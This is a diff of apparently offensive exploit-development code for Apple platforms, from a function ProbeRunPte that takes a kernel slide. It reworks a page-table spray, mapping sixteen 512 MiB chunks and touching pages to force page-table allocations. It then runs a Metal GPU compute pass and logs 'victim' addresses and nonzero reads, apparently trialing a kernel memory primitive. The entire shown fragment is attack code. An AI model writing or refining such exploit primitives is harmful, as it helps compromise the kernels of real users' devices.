@@ -1676,17 +1676,26 @@ static void ProbeRunPte(uint64_t slide, void (^add)(NSString*)) {
             }
             if (!touched) { add([NSString stringWithFormat:@"pte: trial=%d touch-fail", trial]); continue; }
             long delta = (long)(victimAddr - keeperAddr);
-            /* Force many page-table page allocations: 8 GiB sparse mapping, touch one byte per 32 MiB. */
-            size_t bigSize = 8ULL << 30;
-            uint8_t* big = mmap(NULL, bigSize, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANON, -1, 0);
-            if (big == MAP_FAILED) {
-                add(@"pte: mmap 8G failed");
-                break;
+            /* Force many page-table page allocations: 16 x 512 MiB sparse mappings, touch one byte per 32 MiB. */
+            size_t chunkSize = 512ULL << 20;
+            enum { kChunks = 16 };
+            uint8_t* regs[kChunks];
+            int nregs = 0;
+            for (int ci = 0; ci < kChunks; ++ci) {
+                uint8_t* p = mmap(NULL, chunkSize, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANON, -1, 0);
+                if (p == MAP_FAILED) {
+                    if (ci == 0) add([NSString stringWithFormat:@"pte: mmap chunk failed errno=%d", errno]);
+                    break;
+                }
+                regs[nregs++] = p;
             }
+            if (nregs == 0) break;
             size_t touches = 0;
-            for (size_t off = 0; off < bigSize; off += (32ULL << 20)) { big[off] = 0x55; touches++; }
+            for (int ci = 0; ci < nregs; ++ci) {
+                for (size_t off = 0; off < chunkSize; off += (32ULL << 20)) { regs[ci][off] = 0x55; touches++; }
+            }
             /* Also touch all 16KB pages in first 32MB to fill one L3 table with PTEs. */
-            for (size_t off = 0; off < (32ULL << 20); off += 0x4000ULL) big[off] = 0x66;
+            for (size_t off = 0; off < (32ULL << 20); off += 0x4000ULL) regs[0][off] = 0x66;
 
             id<MTLCommandBuffer> dcb = [q commandBuffer];
             id<MTLComputeCommandEncoder> denc = [dcb computeCommandEncoder];
@@ -1707,9 +1716,9 @@ static void ProbeRunPte(uint64_t slide, void (^add)(NSString*)) {
                     nz++;
                 }
             }
-            add([NSString stringWithFormat:@"pte: trial=%d touches=%zu victim=%#llx status=%ld nz=%d %@", trial, touches,
+            add([NSString stringWithFormat:@"pte: trial=%d chunks=%d touches=%zu victim=%#llx status=%ld nz=%d %@", trial, nregs, touches,
                  (unsigned long long)victimAddr, (long)dcb.status, nz, first]);
-            munmap(big, bigSize);
+            for (int ci = 0; ci < nregs; ++ci) munmap(regs[ci], chunkSize);
         }
         add(@"pte: done");
     }
